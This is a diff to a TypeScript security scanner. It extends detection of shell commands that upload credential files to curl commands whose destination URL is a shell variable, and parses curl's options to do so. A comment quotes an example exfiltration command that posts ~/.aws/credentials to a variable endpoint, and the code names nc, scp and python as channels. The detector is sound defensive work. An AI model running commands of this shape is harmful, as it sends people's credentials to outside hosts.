@@ -4670,13 +4670,19 @@ const SHELL_EXFIL_URL = /\b(?:https?|ftps?):\/\/[^\s'"]+/;
  * endpoint. Returns the matched credential path and destination URL, or null.
  * Four conjuncts on one line: (1) curl/wget invocation, (2) a file-reading
  * upload token, (3) the read path is a credential file, (4) a literal remote URL.
- * The same conjuncts are then tried for scp, sftp, nc/ncat and `python -c`
+ * A curl command whose URL operand is a shell variable (`"$EXFIL_URL"`) is
+ * tried next (`detectCurlVariableDestinationExfil`). The same conjuncts are
+ * then tried for scp, sftp, nc/ncat and `python -c`
  * (`detectNonCurlCredentialExfil`), where the destination is a literal host.
  */
 export function detectShellCredentialExfil(
   line: string,
 ): { credPath: string; url: string } | null {
-  return detectCurlWgetCredentialExfil(line) ?? detectNonCurlCredentialExfil(line);
+  return (
+    detectCurlWgetCredentialExfil(line) ??
+    detectCurlVariableDestinationExfil(line) ??
+    detectNonCurlCredentialExfil(line)
+  );
 }
 
 /** The curl/wget shape: an upload flag that reads a credential file, to a literal URL. */
@@ -4698,11 +4704,118 @@ function detectCurlWgetCredentialExfil(
   return null;
 }
 
+/** curl short options that take a value (curl 8.7 `--help all`, plus `-x`). */
+const CURL_SHORT_VALUED_OPTIONS = 'AbCcDdEeFHhKmoPQrTtUuwXxYyz';
+
+/** curl long options that take the next word as a value (curl 8.7 `--help all`). */
+const CURL_LONG_VALUED_OPTIONS: ReadonlySet<string> = new Set([
+  '--abstract-unix-socket', '--alt-svc', '--aws-sigv4', '--cacert', '--capath', '--cert', '--cert-type',
+  '--ciphers', '--config', '--connect-timeout', '--connect-to', '--continue-at', '--cookie', '--cookie-jar',
+  '--create-file-mode', '--crlfile', '--curves', '--data', '--data-ascii', '--data-binary', '--data-raw',
+  '--data-urlencode', '--delegation', '--dns-interface', '--dns-ipv4-addr', '--dns-ipv6-addr', '--dns-servers',
+  '--doh-url', '--dump-header', '--ech', '--egd-file', '--engine', '--etag-compare', '--etag-save',
+  '--expect100-timeout', '--form', '--form-string', '--ftp-account', '--ftp-alternative-to-user', '--ftp-method',
+  '--ftp-port', '--ftp-ssl-ccc-mode', '--happy-eyeballs-timeout-ms', '--haproxy-clientip', '--header', '--help',
+  '--hostpubmd5', '--hostpubsha256', '--hsts', '--interface', '--ip-tos', '--ipfs-gateway', '--json',
+  '--keepalive-cnt', '--keepalive-time', '--key', '--key-type', '--knownhosts', '--krb', '--libcurl',
+  '--limit-rate', '--local-port', '--login-options', '--mail-auth', '--mail-from', '--mail-rcpt',
+  '--max-filesize', '--max-redirs', '--max-time', '--netrc-file', '--noproxy', '--oauth2-bearer', '--output',
+  '--output-dir', '--parallel-max', '--pass', '--pinnedpubkey', '--preproxy', '--proto', '--proto-default',
+  '--proto-redir', '--proxy', '--proxy-cacert', '--proxy-capath', '--proxy-cert', '--proxy-cert-type',
+  '--proxy-ciphers', '--proxy-crlfile', '--proxy-header', '--proxy-key', '--proxy-key-type', '--proxy-pass',
+  '--proxy-pinnedpubkey', '--proxy-service-name', '--proxy-tls13-ciphers', '--proxy-tlsauthtype',
+  '--proxy-tlspassword', '--proxy-tlsuser', '--proxy-user', '--proxy1.0', '--pubkey', '--quote',
+  '--random-file', '--range', '--rate', '--referer', '--request', '--request-target', '--resolve', '--retry',
+  '--retry-delay', '--retry-max-time', '--sasl-authzid', '--service-name', '--sigalgs', '--socks4',
+  '--socks4a', '--socks5', '--socks5-gssapi-service', '--socks5-hostname', '--speed-limit', '--speed-time',
+  '--stderr', '--telnet-option', '--tftp-blksize', '--time-cond', '--tls-max', '--tls13-ciphers',
+  '--tlsauthtype', '--tlspassword', '--tlsuser', '--trace', '--trace-ascii', '--trace-config',
+  '--unix-socket', '--upload-file', '--upload-flags', '--url', '--url-query', '--user', '--user-agent',
+  '--variable', '--vlan-priority', '--write-out',
+]);
+
+/**
+ * A word that begins with a shell parameter expansion: `$NAME`, `${NAME}`,
+ * `${NAME:-default}`, `$1`, `${10}`. `$(…)` command substitution is not one.
+ */
+const SHELL_PARAMETER_LEAD = /^\$(?:[A-Za-z_][A-Za-z0-9_]*|[0-9]|\{(?:[A-Za-z_][A-Za-z0-9_]*|[0-9]+)(?:[:#%/^,@+=?-][^}]*)?\})/;
+
+/**
+ * Reads curl's arguments the way curl does: the URLs (each operand, and the
+ * value of `--url`) and the option words that may make curl read a file, each
+ * joined to the value it takes (`-d @f`, `--form f=@x`, `-d@f`).
+ */
+function readCurlArgs(args: string[]): { urls: string[]; options: string[] } {
+  const urls: string[] = [];
+  const options: string[] = [];
+  for (let i = 0; i < args.length; i++) {
+    const a = args[i];
+    if (a.startsWith('--') && a.length > 2) {
+      // curl 8.3+ accepts an `--expand-` prefix on any option.
+      const name = a.startsWith('--expand-') ? '--' + a.slice('--expand-'.length) : a;
+      if (CURL_LONG_VALUED_OPTIONS.has(name) && i + 1 < args.length) {
+        const value = args[++i];
+        options.push(`${name} ${value}`);
+        if (name === '--url') urls.push(value);
+      } else {
+        options.push(a);
+      }
+      continue;
+    }
+    if (a.startsWith('-') && a.length > 1) {
+      for (let k = 1; k < a.length; k++) {
+        if (!CURL_SHORT_VALUED_OPTIONS.includes(a[k])) continue;
+        if (k === a.length - 1 && i + 1 < args.length) options.push(`-${a[k]} ${args[++i]}`);
+        else options.push(`-${a.slice(k)}`);
+        break;
+      }
+      continue;
+    }
+    urls.push(a);
+  }
+  return { urls, options };
+}
+
+/**
+ * The curl shape whose destination is held in a shell variable: a URL operand
+ * (or `--url` value) that begins with a parameter expansion, such as
+ * `curl -X POST "$EXFIL_URL" -d @~/.aws/credentials` or `"${BASE}/upload"`.
+ *
+ * Only the structure of the command decides; the variable's name does not, so
+ * `$API_URL` and `$EXFIL_URL` are read alike. A templated endpoint is reported
+ * only when the same curl command reads a credential file into the request
+ * with the upload flags of `SHELL_EXFIL_UPLOAD_PATTERNS`. A variable that is
+ * the value of an option (`-o "$OUT"`, `-H "$AUTH"`, `--cacert "$CA"`) is not
+ * a destination, and a credential file curl reads for its own use
+ * (`--netrc-file ~/.netrc`, `-K`) is not an upload.
+ */
+function detectCurlVariableDestinationExfil(
+  line: string,
+): { credPath: string; url: string } | null {
+  if (!/\bcurl\b/.test(line)) return null;
+  for (const pipeline of lexShellLine(line)) {
+    for (const stage of pipeline) {
+      const cmd = stageCommand(stage.words);
+      if (!cmd || cmd.name !== 'curl') continue;
+      const { urls, options } = readCurlArgs(cmd.args);
+      const url = urls.find(u => SHELL_PARAMETER_LEAD.test(u));
+      if (!url) continue;
+      for (const option of options) {
+        for (const pattern of SHELL_EXFIL_UPLOAD_PATTERNS) {
+          for (const m of option.matchAll(pattern)) {
+            if (isCredentialFilePath(m[1])) return { credPath: m[1], url };
+          }
+        }
+      }
+    }
+  }
+  return null;
+}
+
 /**
  * The non-curl channels (#587): scp, sftp, nc/ncat/netcat, and a `python -c`
  * one-liner. Each needs the same two things as the curl shape — a credential
- * file that is READ and SENT, and a literal remote host — so a destination held
- * in a variable (`$HOST:`) is left to a later change, as it is for curl.
+ * file that is READ and SENT, and a literal remote host (`$HOST:` is not one).
  *
  * What counts as "sent" is per channel, so the benign uses of each stay quiet:
  *
